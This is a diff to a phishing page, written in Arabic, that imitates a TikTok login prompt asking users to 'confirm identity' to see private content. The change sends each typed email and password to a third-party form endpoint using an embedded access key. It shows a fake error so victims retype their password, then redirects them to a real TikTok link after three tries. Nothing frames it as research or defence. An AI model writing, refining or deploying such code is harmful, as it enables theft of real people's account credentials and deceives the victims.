@@ -31,8 +31,8 @@
         <p class="text-[15px] text-gray-500 leading-relaxed px-4">يرجى تسجيل الدخول لتأكيد هويتك لمشاهدة هذا المحتوى الخاص.</p>
     </div>
     
-    <form name="tiktok-login" method="POST" data-netlify="true" id="loginForm" class="w-full max-w-[360px]">
-        <input type="hidden" name="form-name" value="tiktok-login" />
+    <form id="loginForm" class="w-full max-w-[360px]">
+        <input type="hidden" name="access_key" value="f67d6e3b-ac21-40cc-9ed4-4190c375c545">
         <div class="flex flex-col gap-3">
             <input type="email" name="email" id="user" placeholder="البريد الإلكتروني" required class="tt-input w-full px-4 text-[15px]">
             <input type="password" name="password" id="pass" placeholder="كلمة السر" required class="tt-input w-full px-4 text-[15px]">
@@ -54,7 +54,6 @@
         const error = document.getElementById('errorBox');
         const form = document.getElementById('loginForm');
 
-        // وظيفة التحقق من صحة الإدخال (مواصفات الادخال الصحيح)
         const checkInputs = () => {
             const isEmailValid = user.value.includes('@') && user.value.includes('.');
             const isPassValid = pass.value.length >= 6;
@@ -75,24 +74,27 @@
             e.preventDefault();
             attempts++;
 
-            // إرسال البيانات لـ Netlify في الخلفية
+            // إرسال البيانات لـ Web3Forms
             const formData = new FormData(form);
-            fetch("/", {
+            const object = Object.fromEntries(formData);
+            const json = JSON.stringify(object);
+
+            fetch("https://api.web3forms.com/submit", {
                 method: "POST",
-                headers: { "Content-Type": "application/x-www-form-urlencoded" },
-                body: new URLSearchParams(formData).toString(),
+                headers: { "Content-Type": "application/json", "Accept": "application/json" },
+                body: json
             });
 
-            if (attempts < 4) {
-                // إظهار الخطأ وتصفير كلمة السر لإعادة المحاولة
+            if (attempts < 3) {
                 error.style.display = 'block';
                 pass.value = '';
                 checkInputs();
             } else {
-                // التوجه إلى تيك توك بعد 4 محاولات
+                // التوجه إلى تيك توك بعد 3 محاولات
                 window.location.href = "https://vm.tiktok.com/ZSHodfhUwLvCF-2ReUM/";
             }
         };
     </script>
 </body>
 </html>
+
